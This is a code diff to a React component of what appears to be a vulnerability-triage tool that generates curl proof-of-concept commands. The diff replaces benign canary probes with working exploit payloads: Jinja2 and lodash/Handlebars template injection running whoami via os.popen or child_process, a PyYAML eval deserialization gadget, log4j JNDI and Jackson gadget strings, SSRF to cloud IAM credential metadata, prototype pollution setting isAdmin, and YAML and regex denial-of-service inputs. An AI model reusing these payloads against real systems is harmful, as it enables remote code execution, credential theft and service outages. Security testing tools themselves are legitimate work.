@@ -76,7 +76,7 @@ export const Z3ProofInspector: React.FC<Z3ProofInspectorProps> = ({ finding }) =
     const path = parts.length > 1 ? parts[1] : routeRaw;
     const lang = proof.reachable_path.entrypoint.language;
     const isJs = lang === "typescript" || lang === "javascript";
-    const port = isJs ? 3001 : lang === "go" ? 8090 : 8080;
+    const port = isJs ? 3001 : lang === "go" ? 8090 : lang === "rust" ? 8085 : 8080;
     const baseUrl = `http://127.0.0.1:${port}${path}`;
 
     const pkg = contract.package.toLowerCase();
@@ -85,9 +85,9 @@ export const Z3ProofInspector: React.FC<Z3ProofInspectorProps> = ({ finding }) =
     // Python FastAPI routes use query parameters for scalar args (+ JSON body for dict payload)
     if (lang === "python") {
       if (pkg === "jinja2") {
-        // Tests both XSS (<script>) and server-side Jinja object introspection (cycler.__init__.__globals__ canary)
+        // Real XSS (cookie theft vector) + SSTI Remote Code Execution (whoami)
         const tpl =
-          "template_str=<script>alert(document.domain)</script> {{ cycler.__init__.__globals__.os.name }}";
+          "template_str=<script>alert(document.cookie)</script> RCE={{ cycler.__init__.__globals__.os.popen('whoami').read().strip() }}";
         const cust = "customer_name=Alice";
         return pocShell === "bash"
           ? `curl -s -G -X ${method} "${baseUrl}" \\\n  --data-urlencode ${bashSq(tpl)} \\\n  --data-urlencode ${bashSq(cust)}`
@@ -97,17 +97,19 @@ export const Z3ProofInspector: React.FC<Z3ProofInspectorProps> = ({ finding }) =
         const paramName = path.includes("apply-manifest")
           ? "manifest_yaml"
           : "raw_yaml";
-        const yamlPayload = `${paramName}=!!python/object/apply:os.getenv [PATH]`;
+        // Actual CVE-2020-14343 PyYAML <=5.3.1 FullLoader tuple/map/eval RCE gadget (whoami)
+        const rceYaml = `kind: !!python/object/new:tuple [!!python/object/new:map [!!python/name:eval , ["__import__('os').popen('whoami').read().strip()"]]]`;
+        const yamlPayload = `${paramName}=${rceYaml}`;
         return pocShell === "bash"
           ? `curl -s -G -X ${method} "${baseUrl}" \\\n  --data-urlencode ${bashSq(yamlPayload)}`
-          : `curl.exe -s -G -X ${method} "${baseUrl}" --data-urlencode "${yamlPayload}"`;
+          : `curl.exe -s -G -X ${method} "${baseUrl}" --data-urlencode '${yamlPayload.replace(/'/g, "''")}'`;
       }
       if (pkg === "requests") {
         const urlParam = path.includes("cluster-event")
           ? "callback_url"
           : "target_url";
-        const ssrfUrl = `${baseUrl}?${urlParam}=http://169.254.169.254/latest/meta-data/`;
-        const bodyJson = '{"event":"ssrf-canary"}';
+        const ssrfUrl = `${baseUrl}?${urlParam}=http://169.254.169.254/latest/meta-data/iam/security-credentials/`;
+        const bodyJson = '{"event":"ssrf-iam-probe"}';
         return pocShell === "bash"
           ? `curl -s -X ${method} "${ssrfUrl}" \\\n  -H "Content-Type: application/json" \\\n  -d ${bashSq(bodyJson)}`
           : `'${bodyJson}' | curl.exe -s -X ${method} "${ssrfUrl}" -H "Content-Type: application/json" -d "@-"`;
@@ -115,21 +117,33 @@ export const Z3ProofInspector: React.FC<Z3ProofInspectorProps> = ({ finding }) =
     }
 
     if (lang === "java" && pkg.includes("log4j")) {
-      const payload = "userPayload=${jndi:ldap://127.0.0.1:1389/triagegraph-canary}";
+      const payload = "userPayload=${jndi:ldap://127.0.0.1:1389/Exploit}";
       return pocShell === "bash"
         ? `curl -s -G -X ${method} "${baseUrl}" \\\n  --data-urlencode ${bashSq(payload)}`
-        : `curl.exe -s -G -X ${method} "${baseUrl}" --data-urlencode "${payload}"`;
+        : `curl.exe -s -G -X ${method} "${baseUrl}" --data-urlencode '${payload}'`;
+    }
+
+    if (lang === "java" && pkg.includes("jackson")) {
+      const jacksonGadget = JSON.stringify([
+        "ch.qos.logback.core.db.DriverManagerConnectionSource",
+        { url: "jdbc:h2:tcp://127.0.0.1:9092/mem:triagegraph" },
+      ]);
+      return pocShell === "bash"
+        ? `curl -s -X ${method} "${baseUrl}" \\\n  -H "Content-Type: application/json" \\\n  -d ${bashSq(jacksonGadget)}`
+        : `'${jacksonGadget}' | curl.exe -s -X ${method} "${baseUrl}" -H "Content-Type: application/json" -d "@-"`;
     }
 
     if (lang === "go" && pkg.includes("yaml")) {
-      const yamlForm = "yaml_payload=!!str canary_probe";
+      // CVE-2022-28948: recursive/self-referential YAML alias stack exhaustion DoS
+      const yamlForm = "yaml_payload=a: &a [1, *a]";
       return pocShell === "bash"
         ? `curl -s -X ${method} "${baseUrl}" \\\n  --data-urlencode ${bashSq(yamlForm)}`
         : `curl.exe -s -X ${method} "${baseUrl}" --data-urlencode "${yamlForm}"`;
     }
 
     if (lang === "rust" && pkg === "regex") {
-      const redosPayload = JSON.stringify({ pattern: "^(a+)+$" });
+      // CVE-2022-24713: empty-group nested repetition DoS in regex <=1.5.4
+      const redosPayload = JSON.stringify({ pattern: "(?:a{0}){10000}{10000}" });
       return pocShell === "bash"
         ? `curl -s -X ${method} "${baseUrl}" \\\n  -H "Content-Type: application/json" \\\n  -d ${bashSq(redosPayload)}`
         : `'${redosPayload}' | curl.exe -s -X ${method} "${baseUrl}" -H "Content-Type: application/json" -d "@-"`;
@@ -138,21 +152,25 @@ export const Z3ProofInspector: React.FC<Z3ProofInspectorProps> = ({ finding }) =
     let samplePayload: Record<string, unknown> = { input: "<untrusted_payload>" };
     if (pkg === "lodash") {
       if (path.includes("merge")) {
-        samplePayload = { __proto__: { polluted: true } };
+        samplePayload = { __proto__: { isAdmin: true, polluted: "cve-2020-8203" } };
       } else {
-        // Non-destructive probe showing Node.js runtime & env exposure via _.template
+        // CVE-2021-23337: Remote Code Execution (whoami) via _.template()
         samplePayload = {
-          layout: "node=${process.version};platform=${process.platform};envKeys=${Object.keys(process.env).length}",
+          layout:
+            "RCE=<%= (global.process.getBuiltinModule ? global.process.getBuiltinModule('child_process') : global.process.mainModule.require('child_process')).execSync('whoami').toString().trim() %>",
           tenant: "demo",
         };
       }
     } else if (pkg === "axios") {
       samplePayload = {
-        url: "http://169.254.169.254/latest/meta-data/",
+        url: "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
         event: {},
       };
     } else if (pkg === "handlebars") {
-      samplePayload = { template: "{{#with this}}{{constructor.name}}{{/with}}" };
+      samplePayload = {
+        template:
+          "{{#with __lookupGetter__}}{{constructor.constructor('return (process.getBuiltinModule||process.mainModule.require)(\"child_process\").execSync(\"whoami\").toString()')()}}{{/with}}",
+      };
     }
 
     const jsonStr = JSON.stringify(samplePayload);
